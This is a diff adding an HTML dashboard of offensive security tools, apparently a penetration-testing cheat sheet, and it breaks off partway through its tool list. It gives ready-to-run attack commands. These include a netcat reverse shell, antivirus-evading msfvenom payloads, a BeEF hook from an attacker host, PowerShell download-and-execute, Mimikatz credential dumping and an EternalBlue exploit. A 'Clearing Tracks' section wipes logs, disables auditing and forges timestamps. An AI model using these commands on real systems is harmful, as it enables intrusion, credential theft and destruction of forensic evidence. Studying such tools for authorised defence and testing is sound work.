@@ -1,0 +1,314 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Ethical Hacking Tools Dashboard</title>
+<style>
+*{box-sizing:border-box;margin:0;padding:0}
+body{font-family:'Segoe UI',system-ui,sans-serif;background:#0f0f0f;color:#e0e0e0;padding:1rem}
+h1{font-size:20px;font-weight:600;color:#7dd3fc;margin-bottom:4px}
+.subtitle{font-size:12px;color:#6b7280;margin-bottom:14px}
+.top{display:flex;gap:8px;flex-wrap:wrap;margin-bottom:12px;align-items:center}
+.sb{flex:1;min-width:200px;padding:8px 12px;border:1px solid #374151;border-radius:8px;font-size:14px;background:#1f2937;color:#e0e0e0}
+.sb:focus{outline:none;border-color:#3b82f6}
+.pills{display:flex;gap:5px;flex-wrap:wrap;margin-bottom:14px}
+.pill{padding:4px 10px;font-size:11px;border-radius:20px;border:1px solid #374151;background:#1f2937;color:#9ca3af;cursor:pointer;transition:all .15s}
+.pill.on{background:#1d4ed8;color:#bfdbfe;border-color:#1d4ed8}
+.pill:hover:not(.on){background:#374151}
+.stats{display:flex;gap:8px;margin-bottom:14px}
+.stat{background:#1f2937;border-radius:8px;padding:8px 14px;border:1px solid #374151}
+.sn{font-size:20px;font-weight:600;color:#7dd3fc}
+.sl{font-size:11px;color:#6b7280}
+.grid{display:grid;grid-template-columns:repeat(auto-fill,minmax(300px,1fr));gap:10px}
+.card{background:#1a1a2e;border:1px solid #374151;border-radius:10px;overflow:hidden}
+.ch{padding:9px 12px;display:flex;align-items:center;gap:8px;border-bottom:1px solid #374151}
+.ci{width:28px;height:28px;border-radius:6px;display:flex;align-items:center;justify-content:center;font-size:14px;flex-shrink:0}
+.ct{font-size:12px;font-weight:600;color:#e0e0e0}
+.cc{font-size:10px;color:#6b7280;margin-left:auto;background:#374151;padding:2px 6px;border-radius:10px}
+.tlist{padding:4px 0}
+.tr{padding:6px 12px;cursor:pointer;transition:background .1s}
+.tr:hover{background:#1f2937}
+.tn{font-size:12px;font-weight:600;color:#7dd3fc}
+.td{font-size:11px;color:#9ca3af;margin-top:1px}
+.nr{text-align:center;padding:2rem;color:#6b7280;font-size:14px;display:none}
+.overlay{display:none;position:fixed;inset:0;background:rgba(0,0,0,0.7);z-index:99;align-items:center;justify-content:center}
+.overlay.open{display:flex}
+.modal{background:#1a1a2e;border:1px solid #374151;border-radius:12px;padding:1.4rem;max-width:500px;width:92%;max-height:85vh;overflow-y:auto}
+.mc{float:right;cursor:pointer;font-size:18px;color:#6b7280;background:none;border:none;color:#9ca3af}
+.mc:hover{color:#e0e0e0}
+.mt{font-size:17px;font-weight:600;color:#7dd3fc;margin-bottom:4px}
+.ms{font-size:10px;font-weight:600;color:#6b7280;text-transform:uppercase;letter-spacing:.06em;margin:12px 0 5px}
+.mk{background:#0f172a;border:1px solid #374151;border-radius:8px;padding:10px 12px;font-family:'Courier New',monospace;font-size:12px;color:#86efac;white-space:pre-wrap;word-break:break-all;line-height:1.6}
+.mn{font-size:12px;color:#9ca3af;line-height:1.6}
+.badge{display:inline-block;padding:2px 8px;border-radius:10px;font-size:11px;margin-bottom:10px}
+mark{background:#854d0e;color:#fcd34d;border-radius:3px;padding:0 2px}
+</style>
+</head>
+<body>
+<h1>⚔️ Ethical Hacking Tools Dashboard</h1>
+<p class="subtitle">For authorized penetration testing and security research only. Click any tool for usage details.</p>
+<div class="stats" id="st"></div>
+<div class="top">
+  <input class="sb" id="sq" placeholder="🔍 Search tools, commands, descriptions...">
+</div>
+<div class="pills" id="pills"></div>
+<div class="grid" id="grid"></div>
+<div class="nr" id="nr">No tools match your search.</div>
+<div class="overlay" id="ov">
+  <div class="modal">
+    <button class="mc" id="mclose">✕</button>
+    <div class="mt" id="mt"></div>
+    <div id="mc2"></div>
+    <div class="ms">What it does</div>
+    <div class="mn" id="md"></div>
+    <div class="ms">Example usage</div>
+    <div class="mk" id="mk"></div>
+    <div class="ms">Notes / Tips</div>
+    <div class="mn" id="mn"></div>
+  </div>
+</div>
+<script>
+const C=[
+  {id:"recon",l:"Reconnaissance",c:"#1d4ed8",b:"#1e3a5f",i:"🔍"},
+  {id:"scan",l:"Scanning & Enumeration",c:"#065f46",b:"#064e3b",i:"📡"},
+  {id:"vuln",l:"Vulnerability Analysis",c:"#4c1d95",b:"#2e1065",i:"🩺"},
+  {id:"exploit",l:"Exploitation",c:"#7f1d1d",b:"#450a0a",i:"💥"},
+  {id:"post",l:"Post-Exploitation",c:"#78350f",b:"#431407",i:"🔓"},
+  {id:"tracks",l:"Clearing Tracks",c:"#14532d",b:"#052e16",i:"🧹"},
+  {id:"wireless",l:"Wireless Attacks",c:"#7c2d12",b:"#431407",i:"📶"},
+  {id:"web",l:"Web App Attacks",c:"#1e3a5f",b:"#0c1445",i:"🌐"},
+  {id:"pass",l:"Password Attacks",c:"#3b0764",b:"#1a0533",i:"🔑"},
+  {id:"sniff",l:"Sniffing & MitM",c:"#064e3b",b:"#022c22",i:"👁"},
+  {id:"social",l:"Social Engineering",c:"#831843",b:"#500724",i:"🎭"},
+  {id:"malware",l:"Malware & RATs",c:"#7f1d1d",b:"#3b0a0a",i:"🦠"},
+  {id:"phish",l:"Phishing Tools",c:"#78350f",b:"#3b1206",i:"🎣"},
+  {id:"ransom",l:"Ransomware Analysis",c:"#7f1d1d",b:"#3b0a0a",i:"💰"},
+  {id:"spyware",l:"Spyware & Keyloggers",c:"#4c1d95",b:"#1a0533",i:"🕵"},
+  {id:"adv",l:"Advanced / Emerging",c:"#0c4a6e",b:"#082f49",i:"🚀"},
+  {id:"infra",l:"Network Infrastructure",c:"#14532d",b:"#052e16",i:"🏗"},
+  {id:"forensic",l:"Forensics & OSINT",c:"#374151",b:"#1f2937",i:"🗂"},
+  {id:"misc",l:"Frameworks & Misc",c:"#065f46",b:"#022c22",i:"🧰"}
+];
+const T=[
+  {c:"recon",n:"Maltego",d:"Graphical link analysis for OSINT — map domains, emails, IPs",k:"maltego",t:"Visualize relationships between entities; CE version free"},
+  {c:"recon",n:"theHarvester",d:"Gather emails, subdomains, IPs from public sources",k:"theHarvester -d example.com -b google\ntheHarvester -d example.com -b all",t:"Great first passive recon step"},
+  {c:"recon",n:"Recon-ng",d:"Web reconnaissance framework with marketplace modules",k:"recon-ng\n> marketplace install all\n> modules load recon/domains-hosts/bing_domain_web\n> options set SOURCE example.com\n> run",t:"Modular design similar to Metasploit"},
+  {c:"recon",n:"Shodan CLI",d:"Search engine for internet-connected devices and services",k:"shodan search 'apache 2.4' country:NG\nshodan host 8.8.8.8\nshodan search 'default password' org:'TargetCorp'",t:"Requires API key from shodan.io; invaluable for passive recon"},
+  {c:"recon",n:"WHOIS",d:"Query domain registration and ownership information",k:"whois example.com\nwhois 8.8.8.8",t:"Reveals registrar, owner, name servers, registration dates"},
+  {c:"recon",n:"DNSrecon",d:"DNS enumeration — zone transfers, brute force, reverse lookups",k:"dnsrecon -d example.com -t axfr\ndnsrecon -d example.com -t brt -D /usr/share/seclists/Discovery/DNS/subdomains-top1million-5000.txt",t:"Always try zone transfer first — misconfigured DNS leaks everything"},
+  {c:"recon",n:"Fierce",d:"DNS brute-forcing and host discovery tool",k:"fierce --domain example.com\nfierce --domain example.com --wordlist /usr/share/seclists/Discovery/DNS/fierce-hostlist.txt",t:"Discovers non-contiguous IP spaces"},
+  {c:"recon",n:"Amass",d:"In-depth attack surface mapping and subdomain discovery",k:"amass enum -d example.com\namass intel -whois -d example.com\namass enum -passive -d example.com",t:"One of the best tools for subdomain enumeration"},
+  {c:"recon",n:"SpiderFoot",d:"Automated OSINT footprinting with 200+ modules",k:"spiderfoot -s example.com -t INTERNET_NAME\n# Web UI: spiderfoot -l 127.0.0.1:5001",t:"Comprehensive passive intelligence gathering; web UI available"},
+  {c:"recon",n:"Metagoofil",d:"Extract metadata from public documents via Google search",k:"metagoofil -d example.com -t pdf,doc,xls -o results/",t:"Finds usernames, software versions in public documents"},
+  {c:"recon",n:"Google Dorks",d:"Advanced Google search operators for passive recon",k:'site:example.com filetype:pdf\nintitle:"index of" "parent directory"\ninurl:admin ext:php\nsite:example.com ext:sql OR ext:env',t:"No tools needed; Exploit-DB has a full Google Hacking Database"},
+  {c:"recon",n:"linkedin2username",d:"Extract employee usernames from LinkedIn company profiles",k:"python3 linkedin2username.py -c 'Target Corp'\npython3 linkedin2username.py -c 'Target Corp' -n 5 -s 0",t:"Build targeted wordlists and employee name lists"},
+  {c:"recon",n:"Creepy",d:"Geolocation OSINT from social media photo metadata",k:"# GUI: launch creepy, import target social profiles",t:"Plots target locations from EXIF data in photos"},
+  {c:"recon",n:"FOCA",d:"Metadata extraction and analysis from public documents",k:"# GUI-based (runs on Windows)\n# Upload documents; extracts author, software, paths",t:"Finds usernames and internal paths in doc metadata"},
+  {c:"scan",n:"Nmap",d:"Network mapper — ports, OS, service version detection",k:"nmap -sV -sC -O 192.168.1.1\nnmap -A -p- 192.168.1.1\nnmap --script=vuln 192.168.1.0/24\nnmap -sU -p 53,161 192.168.1.1",t:"The Swiss army knife; -sC runs default scripts, -sV probes versions"},
+  {c:"scan",n:"Masscan",d:"Internet-scale port scanner — much faster than Nmap",k:"masscan -p1-65535 192.168.1.0/24 --rate=10000\nmasscan -p80,443,8080 0.0.0.0/0 --rate=100000 --exclude 255.255.255.255",t:"Use with caution — very fast and noisy"},
+  {c:"scan",n:"Netdiscover",d:"ARP scanning for live host discovery on local networks",k:"netdiscover -r 192.168.1.0/24\nnetdiscover -i eth0 -p",t:"Works without DNS; -p for passive mode"},
+  {c:"scan",n:"OpenVAS / GVM",d:"Comprehensive open-source vulnerability assessment",k:"gvm-start\n# Web UI: https://localhost:9392\n# Default login: admin / run: gvm-check-setup",t:"Open-source alternative to Nessus; full VA scanner"},
+  {c:"scan",n:"Nessus",d:"Industry-standard vulnerability scanner",k:"# Web UI: https://localhost:8834\n# Free Essentials: up to 16 IPs",t:"Most comprehensive VA scanner; free Essentials for learning"},
+  {c:"scan",n:"Nikto",d:"Web server vulnerability scanner",k:"nikto -h http://example.com\nnikto -h https://example.com -ssl\nnikto -h http://example.com -Tuning 9",t:"Fast but very noisy — use carefully; -Tuning controls test types"},
+  {c:"scan",n:"Nuclei",d:"Fast template-based vulnerability scanner",k:"nuclei -u https://example.com -t cves/\nnuclei -l targets.txt -t exposures/ -t miscconfigurations/\nnuclei -u https://example.com -severity critical,high",t:"Huge community template library; -severity filters by risk"},
+  {c:"scan",n:"Enum4linux",d:"Enumerate Windows/Samba shares, users, policies",k:"enum4linux -a 192.168.1.5\nenum4linux -U 192.168.1.5\nenum4linux -S 192.168.1.5",t:"Great against SMB targets; -a does everything"},
+  {c:"scan",n:"Gobuster",d:"Directory and vhost brute-forcing tool",k:"gobuster dir -u http://example.com -w /usr/share/wordlists/dirb/common.txt\ngobuster dns -d example.com -w subdomains.txt\ngobuster vhost -u http://example.com -w vhosts.txt",t:"Fast Go-based tool; supports dir, dns, vhost, fuzz modes"},
+  {c:"scan",n:"ffuf",d:"Fast web fuzzer for content discovery and parameter fuzzing",k:"ffuf -w wordlist.txt -u http://example.com/FUZZ\nffuf -w params.txt -u http://example.com/page?FUZZ=test -fc 404\nffuf -w users.txt:USER -w pass.txt:PASS -u http://example.com/login -d 'user=USER&pass=PASS'",t:"-fc filters by status code; extremely flexible"},
+  {c:"scan",n:"WPScan",d:"WordPress vulnerability scanner",k:"wpscan --url http://example.com --enumerate u,p,t\nwpscan --url http://example.com --passwords rockyou.txt --usernames admin",t:"Enumerates plugins, themes, users; built into Kali"},
+  {c:"scan",n:"Dirb",d:"Classic web content scanner using wordlists",k:"dirb http://example.com /usr/share/dirb/wordlists/common.txt\ndirb http://example.com -X .php,.txt,.html",t:"-X adds extension suffix to each word"},
+  {c:"scan",n:"p0f",d:"Passive OS fingerprinting from network traffic",k:"p0f -i eth0 -p -o /tmp/p0f.log",t:"Completely passive — zero packets sent to target"},
+  {c:"scan",n:"NBTscan",d:"Scan for NetBIOS name information on local network",k:"nbtscan 192.168.1.0/24",t:"Quick NetBIOS enumeration; reveals Windows machine names"},
+  {c:"vuln",n:"Metasploit Framework",d:"The premier exploit framework with hundreds of modules",k:"msfconsole\nmsf6 > db_nmap -sV 192.168.1.0/24\nmsf6 > search ms17-010\nmsf6 > use exploit/windows/smb/ms17_010_eternalblue\nmsf6 > set RHOSTS 192.168.1.5\nmsf6 > set PAYLOAD windows/x64/meterpreter/reverse_tcp\nmsf6 > set LHOST 10.10.10.1\nmsf6 > run",t:"Learn all module types: auxiliary, exploit, post, payload, encoder, nop"},
+  {c:"vuln",n:"BeEF",d:"Browser Exploitation Framework — hook and control browsers",k:"beef-xss\n# Web panel: http://localhost:3000/ui/panel\n# Inject hook: <script src='http://attacker:3000/hook.js'><\/script>",t:"Hooks browsers via JavaScript; launch social engineering from panel"},
+  {c:"vuln",n:"Searchsploit",d:"Offline search tool for the Exploit-DB database",k:"searchsploit apache 2.4\nsearchsploit -m 39772\nsearchsploit --www openssh 7.2\nsearchsploit -x 44571",t:"-m copies exploit to current dir; -x opens in browser"},
+  {c:"vuln",n:"OWASP ZAP",d:"Web application security scanner and intercepting proxy",k:"zaproxy\n# CLI: zap-cli quick-scan http://example.com\n# API scan: zap-cli active-scan -u http://example.com",t:"Great for OWASP Top 10 testing; free and feature-rich"},
+  {c:"vuln",n:"Lynis",d:"Security auditing and hardening tool for Linux systems",k:"lynis audit system\nlynis audit system --pentest",t:"Checks hardening config, packages, services; --pentest for more tests"},
+  {c:"vuln",n:"LinPEAS / WinPEAS",d:"Privilege escalation enumeration scripts",k:"# Linux:\ncurl -L https://github.com/carlospolop/PEASS-ng/releases/latest/download/linpeas.sh | sh\n# Windows:\n.\\winPEAS.exe\n.\\winPEAS.exe quiet",t:"First thing to run after getting a shell; reveals priv esc paths"},
+  {c:"vuln",n:"Vega",d:"Open-source GUI web vulnerability scanner",k:"vega\n# Launch, enter target URL, run automated scan",t:"Finds SQLi, XSS, injection flaws; good for beginners"},
+  {c:"exploit",n:"msfvenom",d:"Generate payloads for all platforms and file formats",k:"# Windows EXE:\nmsfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=10.10.10.1 LPORT=4444 -f exe > shell.exe\n# Linux ELF:\nmsfvenom -p linux/x64/meterpreter/reverse_tcp LHOST=10.10.10.1 LPORT=4444 -f elf > shell\n# Android APK:\nmsfvenom -p android/meterpreter/reverse_tcp LHOST=10.10.10.1 LPORT=4444 R > payload.apk\n# Encode to evade AV:\nmsfvenom -p windows/meterpreter/reverse_tcp LHOST=10.10.10.1 LPORT=4444 -e x86/shikata_ga_nai -i 5 -f exe > encoded.exe",t:"-e encodes payload; -i sets iterations; use msfvenom --list payloads"},
+  {c:"exploit",n:"SQLmap",d:"Automated SQL injection detection and database takeover",k:"sqlmap -u 'http://target.com/page?id=1' --dbs\nsqlmap -u 'http://target.com/page?id=1' -D mydb --tables\nsqlmap -u 'http://target.com/page?id=1' -D mydb -T users --dump\nsqlmap -u 'http://target.com/page?id=1' --level=5 --risk=3 --batch",t:"--batch runs non-interactively; --os-shell for command exec"},
+  {c:"exploit",n:"Hydra",d:"Fast multi-protocol network login brute-forcer",k:"hydra -l admin -P rockyou.txt ssh://192.168.1.1\nhydra -L users.txt -P pass.txt ftp://192.168.1.1\nhydra -l admin -P rockyou.txt 192.168.1.1 http-post-form '/login:user=^USER^&pass=^PASS^:incorrect'\nhydra -l admin -P rockyou.txt rdp://192.168.1.1",t:"Supports 50+ protocols; -t sets threads; -V verbose output"},
+  {c:"exploit",n:"Medusa",d:"Parallel network login brute-forcer",k:"medusa -h 192.168.1.1 -u admin -P wordlist.txt -M ssh\nmedusa -h 192.168.1.1 -U users.txt -P pass.txt -M ftp",t:"Alternative to Hydra; often faster for certain modules"},
+  {c:"exploit",n:"SET",d:"Social Engineer Toolkit — automate SE attacks",k:"setoolkit\n# 1) Social-Engineering Attacks\n#   > 2) Website Attack Vectors\n#   > 3) Credential Harvester\n# OR:\n# 1) Spear-Phishing Attack Vectors\n#   > 1) Perform Email Attack\n#   > 2) Create FileFormat Payload",t:"Most comprehensive SE automation on Kali"},
+  {c:"exploit",n:"Commix",d:"Automated OS command injection testing and exploitation",k:"commix --url='http://example.com/ping.php?ip=INJECT'\ncommix --url='http://example.com/page' --data='ip=INJECT'\ncommix --url='http://example.com/?ip=127.0.0.1' --level=3",t:"Auto-detects GET/POST injection points"},
+  {c:"exploit",n:"RouterSploit",d:"Exploitation framework for routers and embedded devices",k:"rsf\nuse scanners/autopwn\nset target 192.168.1.1\nrun\n\n# Or target specific device:\nuse exploits/routers/cisco/cisco_rv110w_rce\nset target 192.168.1.1\nrun",t:"Hundreds of router and IoT device exploits"},
+  {c:"exploit",n:"Veil Framework",d:"AV-evasion payload generation tool",k:"./Veil.py\n# Choose: Evasion\n# List payloads > select python/meterpreter/rev_tcp\n# Set LHOST / LPORT > generate",t:"Generates Python/PowerShell payloads that bypass many AV solutions"},
+  {c:"exploit",n:"XSSer",d:"Automated XSS vulnerability detection and exploitation",k:"xsser --url 'http://example.com/search?q=INJECT' -g '?q='\nxsser --url 'http://example.com/search?q=' --auto",t:"Chaiable with BeEF for advanced browser exploitation"},
+  {c:"post",n:"Meterpreter",d:"Advanced in-memory post-exploitation shell",k:"sysinfo\ngetuid\ngetsystem\nhashdump\ndownload /etc/shadow /tmp/\nupload /tmp/tool.exe C:\\\\Windows\\\\Temp\\\\\nportfwd add -l 8080 -p 80 -r 192.168.1.2\nrun post/multi/recon/local_exploit_suggester",t:"Runs in memory; encrypted; use 'help' to list all commands"},
+  {c:"post",n:"Mimikatz",d:"Extract credentials from Windows memory (LSASS)",k:"# Via meterpreter:\nload kiwi\ncreds_all\nlsa_dump_sam\n\n# Standalone mimikatz.exe:\nprivilege::debug\nsekurlsa::logonPasswords\nlsadump::sam\nlsadump::dcsync /domain:corp.local /user:Administrator",t:"Requires SYSTEM privileges; disable AV first; DCSync needs DA rights"},
+  {c:"post",n:"BloodHound",d:"Active Directory attack path visualization tool",k:"# 1) Collect data with SharpHound:\nSharpHound.exe -c All --outputdirectory C:\\Temp\\\n# 2) Import ZIP into BloodHound GUI\n# 3) Query: 'Shortest Path to Domain Admins'",t:"Maps AD privilege escalation paths; query: Find All Domain Admins"},
+  {c:"post",n:"Impacket",d:"Python suite for Windows protocol interaction and exploitation",k:"psexec.py domain/admin:password@192.168.1.1\nsecretsdump.py domain/admin:pass@dc.corp.local\nwmiexec.py admin:pass@192.168.1.1\ngetTGT.py domain/user:pass -dc-ip 192.168.1.5",t:"Essential for Windows pentesting; supports Pass-the-Hash with -hashes flag"},
+  {c:"post",n:"Empire",d:"PowerShell and Python post-exploitation framework",k:"./empire\n(Empire) > listeners\n(Empire) > uselistener http\n(Empire) > set Name myListener\n(Empire) > execute\n(Empire) > usestager windows/launcher_bat\n(Empire) > set Listener myListener",t:"Excellent for Windows; fileless agents; Starkiller is the web UI"},
+  {c:"post",n:"Cobalt Strike",d:"Commercial adversary simulation and C2 platform",k:"# Team server:\n./teamserver <IP> <password> <C2profile>\n# Connect Cobalt Strike GUI client",t:"Industry standard for red teams; Beacon payload; malleable C2 profiles"},
+  {c:"post",n:"Netcat",d:"TCP/UDP networking Swiss army knife",k:"# Listener:\nnc -lvnp 4444\n# Reverse shell (target):\nnc 10.10.10.1 4444 -e /bin/bash\n# File transfer:\nnc -lvnp 9999 > received_file  # receiver\nnc 10.10.10.1 9999 < file_to_send  # sender",t:"Pre-installed everywhere; use ncat (from nmap) for SSL support"},
+  {c:"post",n:"PowerSploit",d:"PowerShell offensive security modules for post-exploitation",k:"IEX (New-Object Net.WebClient).DownloadString('http://10.10.10.1/PowerView.ps1')\nGet-NetUser\nGet-NetDomain\nFind-LocalAdminAccess\nInvoke-Mimikatz",t:"PowerView for AD recon; Invoke-Shellcode; Invoke-Mimikatz"},
+  {c:"post",n:"Pupy",d:"Cross-platform open-source RAT with encrypted comms",k:"python3 pupysh.py\n> gen -S -o agent.exe windows/x64/meterpreter/reverse_tcp\n> gen -f client -S -o agent.py",t:"In-memory execution; all comms AES-encrypted; cross-platform"},
+  {c:"tracks",n:"clearev (Meterpreter)",d:"Clear all Windows event logs via Meterpreter session",k:"# In active meterpreter session:\nclearev",t:"Wipes Application, System, Security event logs instantly"},
+  {c:"tracks",n:"Timestomp",d:"Modify file timestamps to confuse forensic timeline",k:"# In meterpreter:\ntimestomp C:\\\\Windows\\\\System32\\\\cmd.exe -z '01/01/2000 00:00:00'\ntimestomp C:\\\\malware.exe -b\n# Linux standalone:\ntouch -t 200001010000 /tmp/backdoor",t:"Alters MACE (Modified, Accessed, Created, Entry MFT) timestamps"},
+  {c:"tracks",n:"Wevtutil",d:"Windows built-in event log management tool",k:"wevtutil cl System\nwevtutil cl Security\nwevtutil cl Application\nwevtutil el  # list all logs",t:"Native Windows tool — less suspicious than external tools"},
+  {c:"tracks",n:"Bash History",d:"Remove evidence of Linux shell commands",k:"history -c && history -w\nunset HISTFILE\nexport HISTSIZE=0\nexport HISTFILESIZE=0\nrm -f ~/.bash_history\nln -sf /dev/null ~/.bash_history",t:"Also clear: /var/log/auth.log, /var/log/syslog, ~/.zsh_history"},
+  {c:"tracks",n:"Shred (Linux)",d:"Securely overwrite and delete log files",k:"shred -vfzu /var/log/auth.log\nshred -n 3 -z /var/log/syslog\necho '' > /var/log/wtmp",t:"Multiple overwrites make recovery very difficult"},
+  {c:"tracks",n:"Auditpol",d:"Disable Windows audit policy to suppress logging",k:"auditpol /set /category:* /success:disable /failure:disable\nauditpol /get /category:*  # view current policy",t:"Disables Windows event log generation entirely"},
+  {c:"tracks",n:"PacketWhisper",d:"Covert data exfiltration via DNS steganography",k:"python3 packetWhisper.py",t:"Slow but extremely stealthy; encodes data in DNS queries"},
+  {c:"wireless",n:"Aircrack-ng Suite",d:"Complete WEP/WPA/WPA2 cracking toolkit",k:"# 1. Enable monitor mode:\nairmon-ng start wlan0\n# 2. Capture traffic:\nairodump-ng wlan0mon\n# 3. Target specific AP:\nairodump-ng -c 6 --bssid AA:BB:CC:DD:EE:FF -w capture wlan0mon\n# 4. Deauth client to capture handshake:\naireplay-ng -0 5 -a AA:BB:CC:DD:EE:FF -c 11:22:33:44:55:66 wlan0mon\n# 5. Crack handshake:\naircrack-ng capture-01.cap -w /usr/share/wordlists/rockyou.txt",t:"Check adapter supports injection: aireplay-ng --test wlan0mon"},
+  {c:"wireless",n:"Wifite",d:"Automated wireless attack tool that wraps multiple tools",k:"wifite\nwifite --wpa --wps\nwifite --kill",t:"Automates aircrack, reaver, hashcat; great for beginners"},
+  {c:"wireless",n:"Reaver",d:"WPS PIN brute-force attack tool",k:"reaver -i wlan0mon -b AA:BB:CC:DD:EE:FF -vv\nreaver -i wlan0mon -b AA:BB:CC:DD:EE:FF -vv -K 1",t:"WPS must be enabled on target; -K 1 for Pixie Dust attack"},
+  {c:"wireless",n:"Bettercap",d:"All-in-one MitM, wireless and BLE attack framework",k:"bettercap -iface wlan0\n> wifi.recon on\n> wifi.deauth AA:BB:CC:DD:EE:FF\n> wifi.handshakes.collect on\n# Or with eth0 for ARP poisoning:\nbettercap -iface eth0\n> arp.spoof on\n> net.sniff on",t:"Modern replacement for Ettercap; has web UI"},
+  {c:"wireless",n:"EAPHammer",d:"Targeted evil twin attacks against WPA-Enterprise networks",k:"python3 eaphammer -i wlan0 --channel 6 --auth wpa-eap --essid CorpWifi --creds",t:"Captures RADIUS/EAP credentials from enterprise WPA"},
+  {c:"wireless",n:"Fluxion",d:"Automated evil twin with social engineering captive portal",k:"./fluxion.sh\n# Select: WPA/WPA2 attack > choose AP > Evil Twin AP",t:"Captures handshake then uses portal to lure user into entering PSK"},
+  {c:"wireless",n:"Kismet",d:"Wireless network detector, sniffer and passive IDS",k:"kismet -c wlan0\n# Web UI: http://localhost:2501",t:"Passive mode available; detects hidden SSIDs; logs all AP traffic"},
+  {c:"wireless",n:"hostapd-wpe",d:"Rogue AP for WPA-Enterprise credential capture",k:"hostapd-wpe /etc/hostapd-wpe/hostapd-wpe.conf",t:"Intercepts EAP credentials; decrypt MSCHAPv2 with asleap"},
+  {c:"web",n:"Burp Suite",d:"Essential web proxy, scanner and testing platform",k:"# Launch Burp, configure browser proxy: 127.0.0.1:8080\n# Intercept > modify requests\n# Repeater > manually replay requests\n# Intruder > automated fuzzing\n# Scanner (Pro) > active vulnerability scan",t:"Master these: Intercept, Repeater, Intruder, Decoder, Sequencer"},
+  {c:"web",n:"SQLmap",d:"Full SQL injection automation and DB takeover",k:"sqlmap -u 'http://target/?id=1' --dbs\nsqlmap -u 'http://target/?id=1' -D db -T users --dump\nsqlmap -u 'http://target/login' --data='user=admin&pass=1' --forms\nsqlmap -r request.txt  # from Burp request file",t:"Use -r with saved Burp request for POST injection testing"},
+  {c:"web",n:"XSStrike",d:"Advanced XSS scanning with context-aware payload crafting",k:"python3 xsstrike.py -u 'http://example.com/search?q='\npython3 xsstrike.py -u 'http://example.com/search?q=' --crawl",t:"Fuzzes context-aware payloads; --crawl spiders the site first"},
+  {c:"web",n:"WFuzz",d:"Flexible web application fuzzer",k:"wfuzz -c -z file,wordlist.txt http://example.com/FUZZ\nwfuzz -c -z file,params.txt http://example.com/?FUZZ=test\nwfuzz -c -z file,users.txt -z file,pass.txt http://example.com/login -d 'u=FUZZ&p=FUZ2Z'",t:"-fc to filter status codes; -hl to filter line count"},
+  {c:"web",n:"Dalfox",d:"Fast XSS parameter analysis and automation",k:"dalfox url http://example.com/search?q=test\ndalfox file targets.txt\ndalfox pipe < urls.txt",t:"Go-based; very fast; pipe-friendly for large URL lists"},
+  {c:"web",n:"Sublist3r",d:"Subdomain enumeration using OSINT sources",k:"sublist3r -d example.com -o subdomains.txt\nsublist3r -d example.com -b -p 80,443",t:"Uses Google, Bing, Virustotal, DNSdumpster; -b enables brute force"},
+  {c:"web",n:"Arjun",d:"Hidden HTTP parameter discovery tool",k:"arjun -u https://example.com/api/endpoint\narjun -u https://example.com/api -m POST",t:"Discovers hidden GET/POST parameters that may expand attack surface"},
+  {c:"web",n:"Corsy",d:"CORS misconfiguration scanner",k:"python3 corsy.py -u https://example.com\npython3 corsy.py -i urls.txt",t:"Finds overly-permissive CORS headers that allow data theft"},
+  {c:"pass",n:"Hashcat",d:"GPU-accelerated password hash cracking",k:"# Identify hash:\nhashcat --example-hashes | grep 'TYPE: NTLM'\n# Dictionary attack:\nhashcat -m 1000 hashes.txt rockyou.txt\n# Brute-force mask:\nhashcat -m 1000 hashes.txt -a 3 ?u?l?l?l?d?d?d\n# Rule-based:\nhashcat -m 1000 hashes.txt rockyou.txt -r /usr/share/hashcat/rules/best64.rule",t:"-m sets hash type; -a 0 = dict, -a 3 = mask/brute; see hashcat.net/wiki"},
+  {c:"pass",n:"John the Ripper",d:"Classic versatile password cracker",k:"# Auto-detect hash type:\njohn hashes.txt\n# With wordlist:\njohn --wordlist=/usr/share/wordlists/rockyou.txt hashes.txt\n# Show cracked:\njohn --show hashes.txt\n# List formats:\njohn --list=formats | grep -i ntlm",t:"Prepare with: unshadow /etc/passwd /etc/shadow > combined.txt"},
+  {c:"pass",n:"CeWL",d:"Custom wordlist generator from target websites",k:"cewl http://example.com -m 6 -w wordlist.txt\ncewl http://example.com -m 5 -w wordlist.txt --with-numbers",t:"Generates targeted wordlist; --with-numbers includes words+digits"},
+  {c:"pass",n:"Crunch",d:"Generate wordlists by character set and pattern",k:"crunch 8 12 abcdefghijklmnopqrstuvwxyz0123456789 -o list.txt\ncrunch 8 8 -t pass@@@@\ncrunch 6 6 -t @@Pass@@",t:"-t sets pattern; @ = lowercase, , = uppercase, % = digit, ^ = symbol"},
+  {c:"pass",n:"Hydra",d:"Multi-protocol network login brute-forcer",k:"hydra -l admin -P rockyou.txt ssh://192.168.1.1\nhydra -L users.txt -P pass.txt 192.168.1.1 smb\nhydra -l admin -P rockyou.txt rdp://192.168.1.1\nhydra -l root -P pass.txt mysql://192.168.1.1",t:"Use -t 4 for SSH (more threads get banned); -vV for verbose"},
+  {c:"pass",n:"RainbowCrack",d:"Hash cracking using precomputed rainbow tables",k:"rcrack . -h 5f4dcc3b5aa765d61d8327deb882cf99\nrcrack tables/ -l hashes.txt",t:"Download precomputed tables from project-rainbowcrack.com"},
+  {c:"pass",n:"Ophcrack",d:"Windows NTLM/LM cracker with rainbow tables",k:"ophcrack\n# Load SAM file and rainbow tables in GUI\n# Or: ophcrack -t tables/ -f hashes.txt",t:"Best against Windows LM/NTLM; free tables on ophcrack.sf.net"},
+  {c:"sniff",n:"Wireshark",d:"Network protocol analyzer and packet capture tool",k:"wireshark\n# CLI capture:\ntshark -i eth0 -w capture.pcap\n# Filter and analyze:\ntshark -r capture.pcap -Y 'http.request'\nwireshark -r capture.pcap",t:"Master display filters: ip.addr==x, tcp.port==80, http.request.method==POST"},
+  {c:"sniff",n:"tcpdump",d:"Lightweight command-line packet capture",k:"tcpdump -i eth0 -w capture.pcap\ntcpdump -i eth0 port 80 -A\ntcpdump -i eth0 host 192.168.1.5 -w host.pcap\ntcpdump -i eth0 'tcp port 21 and (((ip[2:2] - ((ip[0]&0xf)<<2)) - ((tcp[12]&0xf0)>>2)) != 0)'",t:"Use -A for ASCII output; -X for hex+ASCII; -c N to limit packets"},
+  {c:"sniff",n:"Ettercap",d:"MitM attacks — ARP poisoning and protocol dissection",k:"ettercap -G\n# CLI ARP poison:\nettercap -T -q -i eth0 -M arp:remote /192.168.1.1// /192.168.1.5//\n# With plugin:\nettercap -TqMarp:remote /192.168.1.1// /192.168.1.5// -P dns_spoof",t:"Classic tool; use Bettercap for more modern functionality"},
